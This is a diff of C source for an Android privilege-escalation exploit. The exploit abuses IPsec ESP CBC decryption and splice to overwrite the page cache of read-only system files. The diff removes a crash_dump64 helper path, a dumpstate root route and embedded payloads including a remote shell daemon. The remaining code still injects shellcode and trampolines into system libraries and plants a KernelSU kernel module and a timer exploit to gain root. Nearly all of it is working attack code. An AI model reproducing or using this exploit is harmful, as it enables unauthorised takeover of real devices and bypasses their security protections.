@@ -19,10 +19,6 @@
 
 #define eos(s) (s + strlen(s))
 
-/* ANG-L21 (API 29): no runtime APEX, binary lives in /system/bin */
-static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump64";
-static char    g_target_path[64];
-
 static int      g_encap_port;
 static int      g_sender_port;
 static uint32_t g_spi;
@@ -53,73 +49,12 @@ static void compute_iv(const uint8_t old_content[16], const uint8_t desired[16],
         iv[i] = dec[i] ^ desired[i];
 }
 
-/* vfork + exec crash_dump64 (splicehelper); dup2 write_fd onto target_fd in child.
- * Pass mode="r" for read, NULL for write-splice.
- * Returns waitpid status, or -1 if clone fails (already logged).
- */
-static int spawn_crash_dump(off_t offset, int write_fd, int target_fd, const char *mode)
-{
-    char offstr[24];
-    snprintf(offstr, sizeof(offstr), "%ld", (long)offset);
-    int pid = (int)syscall(__NR_clone, SIGCHLD | CLONE_VFORK | CLONE_VM, 0, 0, 0, 0);
-    if (pid < 0) { printf("vfork failed: %s\n", strerror(errno)); return -1; }
-    if (pid == 0) {
-        if (write_fd != target_fd && dup2(write_fd, target_fd) < 0) _exit(1);
-        if (mode)
-            execl(kCrashDump, "crashdump64", offstr, g_target_path, mode, NULL);
-        else
-            execl(kCrashDump, "crashdump64", offstr, g_target_path, NULL);
-        _exit(1);
-    }
-    int st = 0;
-    TEMP_FAILURE_RETRY(waitpid(pid, &st, 0));
-    return st;
-}
-
-/* Read 16 bytes from vendor file at offset using crash_dump bridge (read mode).
- */
-static int read_vendor_content(off_t offset, uint8_t buf[16]) {
-    int rdpipe[2];
-    if (pipe(rdpipe) < 0) { printf("pipe failed: %s\n", strerror(errno)); return -1; }
-
-    int status = spawn_crash_dump(offset, rdpipe[1], 0, "r");
-    close(rdpipe[1]);
-    int n = 0;
-    if (status >= 0 && WIFEXITED(status) && WEXITSTATUS(status) == 0)
-        n = (int)TEMP_FAILURE_RETRY(read(rdpipe[0], buf, 16));
-    close(rdpipe[0]);
-    if (status < 0) return -1;
-    if (n != 16) {
-        if (WIFEXITED(status)) {
-            static const char *const exit_meanings[] = {
-                [0] = "success",
-                [1] = "open vendor file failed or read returned < 16 bytes",
-                [2] = "write to pipe returned < 16 bytes",
-                [3] = "OUT_FD is not a pipe (fd sanitized by SELinux domain transition?)",
-            };
-            int ec = WEXITSTATUS(status);
-            const char *meaning = (ec < 4) ? exit_meanings[ec] : "unknown";
-            printf("read_vendor at 0x%lx got %d bytes: %s\n",
-                     (long)offset, n, meaning);
-        } else if (WIFSIGNALED(status))
-            printf("read_vendor at 0x%lx got %d bytes: signal %d\n",
-                     (long)offset, n, WTERMSIG(status));
-        else
-            printf("read_vendor at 0x%lx got %d bytes: status 0x%x\n",
-                     (long)offset, n, status);
-        return -1;
-    }
-    return 0;
-}
-
 /* Send one CBC write.
  * ESP layout: SPI(4) + Seq(4) + IV(16) + ciphertext==file_page(16) = 40 bytes.
- * use_helper=0: splice file_fd page directly (system file, untrusted_app can open)
- * use_helper=1: exec crash_dump64 (splicehelper splice mode) to put vendor page in pipe
- * sk_send: connected UDP socket, created once by patch_file_cbc and reused across writes.
+ * The target page is spliced from the app's read-only file descriptor.
  */
-static int do_one_write_cbc(int pipe_rd, int pipe_wr, int sk_send, int file_fd, off_t offset,
-                            const uint8_t iv[16], int use_helper) {
+static int do_one_write_cbc(int pipe_rd, int pipe_wr, int sk_send, int file_fd,
+                            off_t offset, const uint8_t iv[16]) {
     uint8_t hdr[24];
     *(uint32_t *)(hdr + 0) = htonl(g_spi);
     *(uint32_t *)(hdr + 4) = htonl(g_seq++);
@@ -130,18 +65,9 @@ static int do_one_write_cbc(int pipe_rd, int pipe_wr, int sk_send, int file_fd, 
         printf("vmsplice hdr failed: %s\n", strerror(errno)); return -1;
     }
 
-    if (use_helper) {
-        int st = spawn_crash_dump(offset, pipe_wr, 1, NULL);
-        if (st < 0) return -1;
-        if (!(WIFEXITED(st) && WEXITSTATUS(st) == 0)) {
-            printf("splice helper failed status=0x%x\n", st);
-            return -1;
-        }
-    } else {
-        off_t off = offset;
-        if (splice(file_fd, &off, pipe_wr, NULL, 16, SPLICE_F_MOVE) != 16) {
-            printf("splice file failed: %s\n", strerror(errno)); return -1;
-        }
+    off_t off = offset;
+    if (splice(file_fd, &off, pipe_wr, NULL, 16, SPLICE_F_MOVE) != 16) {
+        printf("splice file failed: %s\n", strerror(errno)); return -1;
     }
 
     ssize_t s = splice(pipe_rd, NULL, sk_send, NULL, 40, 0);
@@ -149,14 +75,11 @@ static int do_one_write_cbc(int pipe_rd, int pipe_wr, int sk_send, int file_fd, 
     return 0;
 }
 
-/* Patch len bytes of payload into file starting at file offset foff.
- * Writes in 16-byte CBC blocks.
- * For system files (use_helper=0): reads old_content with pread().
- * For vendor files (use_helper=1): reads old_content via crash_dump bridge.
- * len must be a multiple of 16.
+/* Patch len bytes of payload into a readable system file at offset foff.
+ * Writes in 16-byte CBC blocks. len must be a multiple of 16.
  */
 static int patch_file_cbc(const char *path, const char *payload, size_t len,
-                           size_t foff, int use_helper) {
+                           size_t foff) {
     if (len % 16 != 0) {
         printf("patch_file_cbc: len=%zu not multiple of 16\n", len);
         return -1;
@@ -183,21 +106,16 @@ static int patch_file_cbc(const char *path, const char *payload, size_t len,
         close(sk_send); return -1;
     }
 
-    int file_fd = -1;
-    if (!use_helper) {
-        file_fd = open(path, O_RDONLY);
-        if (file_fd < 0) {
-            printf("open %s failed: %s\n", path, strerror(errno));
-            close(sk_send); return -1;
-        }
+    int file_fd = open(path, O_RDONLY);
+    if (file_fd < 0) {
+        printf("open %s failed: %s\n", path, strerror(errno));
+        close(sk_send); return -1;
     }
 
     int pfd[2];
     if (pipe(pfd) < 0) {
         printf("pipe failed: %s\n", strerror(errno));
-        if (!use_helper) close(file_fd);
-        close(sk_send);
-        return -1;
+        close(file_fd); close(sk_send); return -1;
     }
 
     int rc = 0;
@@ -205,15 +123,9 @@ static int patch_file_cbc(const char *path, const char *payload, size_t len,
         off_t off = (off_t)(foff + i * 16);
         uint8_t old_content[16] = {0};
 
-        if (use_helper) {
-            if (read_vendor_content(off, old_content) < 0) {
-                rc = -1; break;
-            }
-        } else {
-            if (pread(file_fd, old_content, 16, off) != 16) {
-                printf("pread at 0x%lx failed: %s\n", (long)off, strerror(errno));
-                rc = -1; break;
-            }
+        if (pread(file_fd, old_content, 16, off) != 16) {
+            printf("pread at 0x%lx failed: %s\n", (long)off, strerror(errno));
+            rc = -1; break;
         }
 
         uint8_t desired[16] = {0};
@@ -222,14 +134,14 @@ static int patch_file_cbc(const char *path, const char *payload, size_t len,
         uint8_t iv[16];
         compute_iv(old_content, desired, iv);
 
-        if (do_one_write_cbc(pfd[0], pfd[1], sk_send, file_fd, off, iv, use_helper) < 0) {
+        if (do_one_write_cbc(pfd[0], pfd[1], sk_send, file_fd, off, iv) < 0) {
             printf("write #%zu at 0x%lx failed\n", i, (long)off);
             rc = -1; break;
         }
     }
 
     close(pfd[0]); close(pfd[1]);
-    if (!use_helper) close(file_fd);
+    close(file_fd);
     close(sk_send);
     if (rc == 0) printf("patched %zu bytes to %s+0x%zx\n", len, path, foff);
     return rc;
@@ -241,33 +153,6 @@ extern char libcxx_start[];
 extern char libcxx_data[];
 extern uint32_t libcxx_len;
 extern char libcxx_first_inst_copy[];
-
-asm(
-    ".section .rodata\n"
-    ".global splice_helper_start\n.global splice_helper_end\n"
-    "splice_helper_start:\n.incbin \"splicehelper\"\nsplice_helper_end:\n"
-);
-
-asm(
-    ".section .rodata\n"
-    ".global launcher_start\n.global launcher_end\n"
-    "launcher_start:\n.incbin \"launcher\"\nlauncher_end:\n"
-);
-extern char launcher_start[], launcher_end[];
-
-asm(
-    ".section .rodata\n"
-    ".global tiny_rshd_start\n.global tiny_rshd_end\n"
-    "tiny_rshd_start:\n.incbin \"tiny_rshd\"\ntiny_rshd_end:\n"
-);
-extern char tiny_rshd_start[], tiny_rshd_end[];
-
-asm(
-    ".section .rodata\n"
-    ".global matepadroot_ko_start\n.global matepadroot_ko_end\n"
-    "matepadroot_ko_start:\n.incbin \"matepadroot.ko\"\nmatepadroot_ko_end:\n"
-);
-extern char matepadroot_ko_start[], matepadroot_ko_end[];
 
 asm(
     ".section .rodata\n"
@@ -290,8 +175,6 @@ asm(
 );
 extern char bky_profile_start[], bky_profile_end[];
 
-extern char splice_helper_start[], splice_helper_end[];
-
 /* Pad payload to a multiple of 16 bytes in a heap buffer. Caller must free(). */
 static char *pad16(const char *data, size_t len, size_t *out_len) {
     size_t padded = (len + 15) & ~(size_t)15;
@@ -300,33 +183,6 @@ static char *pad16(const char *data, size_t len, size_t *out_len) {
     *out_len = padded;
     return buf;
 }
-
-/* Write splicehelper into crash_dump64 page cache. */
-static int patch_helper(void) {
-    size_t len;
-    char *buf = pad16(splice_helper_start,
-                      (size_t)(splice_helper_end - splice_helper_start), &len);
-    if (!buf) { printf("patch: crash_dump64 - pad16 alloc failed\n"); return -1; }
-    printf("patch: crash_dump64 <- splicehelper (%zu bytes)\n", len);
-    int ret = patch_file_cbc(kCrashDump, buf, len, 0, 0);
-    if (ret) { free(buf); printf("patch: crash_dump64 patch failed: %d\n", ret); return ret; }
-
-    uint8_t verify[16];
-    int vfd = open(kCrashDump, O_RDONLY);
-    if (vfd >= 0) {
-        ssize_t n = pread(vfd, verify, 16, 16);
-        close(vfd);
-        if (n == 16 && memcmp(verify, buf + 16, 16) != 0) {
-            printf("patch: crash_dump64 verification failed\n");
-            printf("patch: DEVICE NOT VULNERABLE\n");
-            free(buf);
-            return -1;
-        }
-    }
-    free(buf);
-    return 0;
-}
-
 
 int find_hook_target(const char *lib, const char *sym,
                      uint64_t *hook, uint64_t *payload, uint32_t *first_insn,
@@ -378,7 +234,7 @@ static int patch_hook(const char *lib, const char *sym,
     restore->valid         = 1;
 
     printf("patch: %s <- shellcode (%zu bytes)\n", lib, padded);
-    int ret = patch_file_cbc(lib, buf, padded, shell_off, 0);
+    int ret = patch_file_cbc(lib, buf, padded, shell_off);
     free(buf);
     if (ret) { printf("patch: %s shellcode patch failed: %d\n", lib, ret); return ret; }
 
@@ -387,7 +243,7 @@ static int patch_hook(const char *lib, const char *sym,
     memcpy(blk, restore->tramp_orig, 16);
     memcpy(&blk[pos], &hook_insn, 4);
     printf("patch: %s <- trampoline (16 bytes)\n", lib);
-    int ret2 = patch_file_cbc(lib, (char *)blk, 16, (size_t)aligned, 0);
+    int ret2 = patch_file_cbc(lib, (char *)blk, 16, (size_t)aligned);
     if (ret2) printf("patch: %s trampoline patch failed: %d\n", lib, ret2);
     return ret2;
 }
@@ -454,37 +310,6 @@ static int setup(int argc, char **argv) {
     return 0;
 }
 
-static void set_target(const char *path) {
-    snprintf(g_target_path, sizeof(g_target_path), "%s", path);
-}
-
-static int patch_dumpstate_route(void) {
-    printf("\n=== dumpstate root route ===\n");
-    if (patch_helper() != 0) {
-        printf("dumpstate: patch_helper failed\n");
-        return 3;
-    }
-    size_t plen;
-    char *buf = pad16(launcher_start, (size_t)(launcher_end - launcher_start), &plen);
-    if (!buf) return 3;
-    set_target("/system/bin/dumpstate");
-    printf("dumpstate launcher: patching %zu bytes to /system/bin/dumpstate\n", plen);
-    int ret = patch_file_cbc("/system/bin/dumpstate", buf, plen, 0, 1);
-    free(buf);
-    printf("dumpstate patch rc=%d\n", ret);
-    if (ret) return 4;
-
-    buf = pad16(tiny_rshd_start, (size_t)(tiny_rshd_end - tiny_rshd_start), &plen);
-    if (!buf) return 3;
-    set_target("/system/bin/mini-keyctl");
-    printf("mini-keyctl payload: patching %zu bytes\n", plen);
-    ret = patch_file_cbc("/system/bin/mini-keyctl", buf, plen, 0, 1);
-    free(buf);
-    printf("mini-keyctl patch rc=%d\n", ret);
-    if (ret) return 5;
-    return 0;
-}
-
 static int patch_runtime_payloads(void) {
     printf("\n=== kernel module / timer payloads ===\n");
     size_t plen;
@@ -495,9 +320,8 @@ static int patch_runtime_payloads(void) {
      *    runtime; init is allowed to load system_file modules via finit_module. */
     buf = pad16(ksu_bky_ko_start, (size_t)(ksu_bky_ko_end - ksu_bky_ko_start), &plen);
     if (!buf) return 3;
-    set_target("/system/etc/NOTICE.txt");
     printf("ksu_bky.ko: patching %zu bytes to /system/etc/NOTICE.txt\n", plen);
-    int ret = patch_file_cbc("/system/etc/NOTICE.txt", buf, plen, 0, 0);
+    int ret = patch_file_cbc("/system/etc/NOTICE.txt", buf, plen, 0);
     free(buf);
     printf("ksu_bky.ko patch rc=%d\n", ret);
     if (ret) return 4;
@@ -505,9 +329,8 @@ static int patch_runtime_payloads(void) {
     /* 2. Dynamic timer exploit -> unused system_file container (/system/bin/ld.mc). */
     buf = pad16(timer_dyn_start, (size_t)(timer_dyn_end - timer_dyn_start), &plen);
     if (!buf) return 3;
-    set_target("/system/bin/ld.mc");
     printf("timer_dyn: patching %zu bytes to /system/bin/ld.mc\n", plen);
-    ret = patch_file_cbc("/system/bin/ld.mc", buf, plen, 0, 0);
+    ret = patch_file_cbc("/system/bin/ld.mc", buf, plen, 0);
     free(buf);
     printf("timer_dyn patch rc=%d\n", ret);
     if (ret) return 5;
@@ -515,9 +338,8 @@ static int patch_runtime_payloads(void) {
     /* 3. Timer profile JSON -> unused system_file container. */
     buf = pad16(bky_profile_start, (size_t)(bky_profile_end - bky_profile_start), &plen);
     if (!buf) return 3;
-    set_target("/system/etc/native_packages_z.xml");
     printf("bky_profile: patching %zu bytes to /system/etc/native_packages_z.xml\n", plen);
-    ret = patch_file_cbc("/system/etc/native_packages_z.xml", buf, plen, 0, 0);
+    ret = patch_file_cbc("/system/etc/native_packages_z.xml", buf, plen, 0);
     free(buf);
     printf("bky_profile patch rc=%d\n", ret);
     if (ret) return 6;
@@ -527,10 +349,6 @@ static int patch_runtime_payloads(void) {
 
 static int exploit(void) {
     printf("\n=== exploit (patching files) ===\n");
-    if (patch_dumpstate_route() != 0) {
-        printf("ERROR: dumpstate root route patch failed\n");
-        return 3;
-    }
     if (patch_runtime_payloads() != 0) {
         printf("ERROR: runtime payload patch failed\n");
         return 3;
@@ -558,7 +376,7 @@ static int exploit(void) {
     printf("\n=== init ===\n");
     for (int i = 0; i < 12; i++) { createOrphanProcess(); usleep(150000); }
     sleep(5);
-    printf("done - root shell and automatic SELinux patch starting\n");
+    printf("done - KernelSU kernel module load triggered\n");
     return 0;
 }
 
